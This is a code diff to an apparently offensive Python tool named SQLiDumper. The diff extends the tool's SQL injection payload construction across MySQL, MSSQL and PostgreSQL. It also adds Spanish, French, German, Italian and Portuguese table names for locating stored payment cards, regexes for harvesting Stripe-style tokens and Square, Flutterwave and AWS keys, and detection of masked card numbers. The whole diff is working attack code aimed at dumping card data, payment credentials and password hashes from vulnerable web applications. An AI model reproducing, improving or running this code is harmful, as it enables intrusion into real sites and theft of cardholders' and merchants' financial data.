@@ -77,6 +77,12 @@ class SQLiDumper:
             "payment_cards", "billing_cards", "card_details", "carddata",
             "stored_cards", "customer_cards", "user_cards", "payment_methods",
             "saved_cards", "card_tokens", "payment_profiles",
+            # v8.0: Multilingual table names
+            "tarjetas", "tarjeta_credito", "datos_tarjeta",  # Spanish
+            "cartes", "carte_credit", "carte_bancaire",  # French
+            "kreditkarten", "kartendaten", "zahlungskarte",  # German
+            "carte_credito", "dati_carta", "pagamento_carta",  # Italian
+            "cartoes", "cartao_credito", "dados_cartao",  # Portuguese
         ],
         "payments": [
             "payments", "payment", "transactions", "transaction", "orders",
@@ -85,6 +91,11 @@ class SQLiDumper:
             "sales_order_payment", "order_payment", "payment_info",
             "payment_transaction", "payment_log", "payment_history",
             "stripe_payments", "paypal_payments", "braintree_transactions",
+            # v8.0: Multilingual
+            "pagos", "transacciones", "pedidos", "factura",  # Spanish
+            "paiements", "commandes", "factures",  # French
+            "zahlungen", "bestellungen", "rechnungen",  # German
+            "pagamenti", "ordini", "fatture",  # Italian
         ],
         # ---- Gateway keys / config (Stripe, PayPal, etc.) ----
         "gateway_config": [
@@ -390,13 +401,27 @@ class SQLiDumper:
             # AWS keys
             elif re.match(r'AKIA[0-9A-Z]{16}', val_str):
                 key_entry[col] = val_str
+            # v8.0: Tokenized card data (replayable in some gateway configs)
+            elif re.match(r'(?:tok|pm|pi|cus|sub|ch|card)_[A-Za-z0-9]{14,50}$', val_str):
+                key_entry[col] = val_str  # Treat tokens as gateway-level data
+            # v8.0: Adyen/Square/Flutterwave keys
+            elif re.match(r'(?:test|live)_[A-Za-z0-9]{20,}$', val_str):
+                key_entry[col] = val_str
+            elif re.match(r'sq0[a-z]{3}-[A-Za-z0-9_-]{20,}$', val_str):
+                key_entry[col] = val_str
+            elif re.match(r'FLWSECK-[A-Za-z0-9]{20,}$', val_str):
+                key_entry[col] = val_str
             # Card numbers (Luhn-checkable 13-19 digit numbers)
             elif re.match(r'^[3-6]\d{12,18}$', val_str.replace(" ", "").replace("-", "")):
                 card_entry[col] = val_str
+            # v8.0: Masked PAN (indicates card storage — the DB likely has full PANs elsewhere)
+            elif re.match(r'^\d{4}[*Xx]{4,8}\d{4}$', val_str):
+                card_entry[col] = val_str
         
-        # Only count as a card if there's an actual card number
+        # Only count as a card if there's an actual card number or masked PAN
         has_card_number = any(
             re.match(r'^[3-6]\d{12,18}$', str(v).replace(' ', '').replace('-', ''))
+            or re.match(r'^\d{4}[*Xx]{4,8}\d{4}$', str(v))
             for v in card_entry.values()
         ) if card_entry else False
         if card_entry and has_card_number:
@@ -449,6 +474,28 @@ class SQLiDumper:
                 prefix = " AND 1=2 "
         
         return (prefix, suffix, False)
+
+    @staticmethod
+    def _dbms_marker_wrap(dbms: str, marker_s_hex: str, marker_e_hex: str,
+                          marker_s: str, marker_e: str, expr: str) -> str:
+        """Wrap an SQL expression with marker delimiters in DBMS-appropriate syntax.
+
+        MySQL/SQLite → ``CONCAT(0x…, expr, 0x…)``
+        MSSQL → ``0x… + CAST((expr) AS VARCHAR(MAX)) + 0x…``
+        PostgreSQL → ``CHR(…)||…||(expr)||CHR(…)||…``
+        Others → MySQL-style fallback
+        """
+        if dbms in ("mysql", "sqlite"):
+            return f"CONCAT(0x{marker_s_hex},{expr},0x{marker_e_hex})"
+        elif dbms == "mssql":
+            # MSSQL: 0x hex literals implicitly convert to varchar
+            return f"0x{marker_s_hex}+CAST(({expr}) AS VARCHAR(MAX))+0x{marker_e_hex}"
+        elif dbms == "postgresql":
+            chr_s = "||".join(f"CHR({ord(c)})" for c in marker_s)
+            chr_e = "||".join(f"CHR({ord(c)})" for c in marker_e)
+            return f"{chr_s}||({expr})||{chr_e}"
+        else:
+            return f"CONCAT(0x{marker_s_hex},{expr},0x{marker_e_hex})"
 
     def _inject_value(self, original: str, query: str, is_replace: bool) -> str:
         """Build the parameter value for injection.
@@ -1727,16 +1774,9 @@ class SQLiDumper:
             
             for col_idx in sqli.injectable_columns[:1]:
                 nl = null_list.copy()
-                if dbms in ("mysql", "sqlite"):
-                    nl[col_idx] = f"CONCAT(0x{marker_s_hex},{query_expr},0x{marker_e_hex})"
-                elif dbms == "mssql":
-                    nl[col_idx] = f"CHAR(0x{marker_s_hex})+({query_expr})+CHAR(0x{marker_e_hex})"
-                elif dbms == "postgresql":
-                    chr_s = "||".join(f"CHR({ord(c)})" for c in marker_s)
-                    chr_e = "||".join(f"CHR({ord(c)})" for c in marker_e)
-                    nl[col_idx] = f"{chr_s}||({query_expr})||{chr_e}"
-                else:
-                    nl[col_idx] = f"CONCAT(0x{marker_s_hex},{query_expr},0x{marker_e_hex})"
+                nl[col_idx] = self._dbms_marker_wrap(
+                    dbms, marker_s_hex, marker_e_hex, marker_s, marker_e, query_expr
+                )
                 
                 q = f"{prefix}UNION ALL SELECT {','.join(nl)}{suffix}"
                 test_params = params.copy()
@@ -1783,7 +1823,9 @@ class SQLiDumper:
         
         for col_idx in sqli.injectable_columns[:1]:
             nl = null_list.copy()
-            nl[col_idx] = f"CONCAT(0x{marker_s_hex},{file_query},0x{marker_e_hex})"
+            nl[col_idx] = self._dbms_marker_wrap(
+                dbms, marker_s_hex, marker_e_hex, marker_s, marker_e, file_query
+            )
             
             q = f"{prefix}UNION ALL SELECT {','.join(nl)}{suffix}"
             test_params = params.copy()
@@ -1828,7 +1870,9 @@ class SQLiDumper:
         
         for col_idx in sqli.injectable_columns[:1]:
             nl = null_list.copy()
-            nl[col_idx] = f"CONCAT(0x{marker_s_hex},{hash_query},0x{marker_e_hex})"
+            nl[col_idx] = self._dbms_marker_wrap(
+                dbms, marker_s_hex, marker_e_hex, marker_s, marker_e, hash_query
+            )
             
             q = f"{prefix}UNION ALL SELECT {','.join(nl)}{suffix}"
             test_params = params.copy()
@@ -1873,7 +1917,9 @@ class SQLiDumper:
         
         for col_idx in sqli.injectable_columns[:1]:
             nl = null_list.copy()
-            nl[col_idx] = f"CONCAT(0x{marker_s_hex},{db_query},0x{marker_e_hex})"
+            nl[col_idx] = self._dbms_marker_wrap(
+                dbms, marker_s_hex, marker_e_hex, marker_s, marker_e, db_query
+            )
             
             q = f"{prefix}UNION ALL SELECT {','.join(nl)}{suffix}"
             test_params = params.copy()
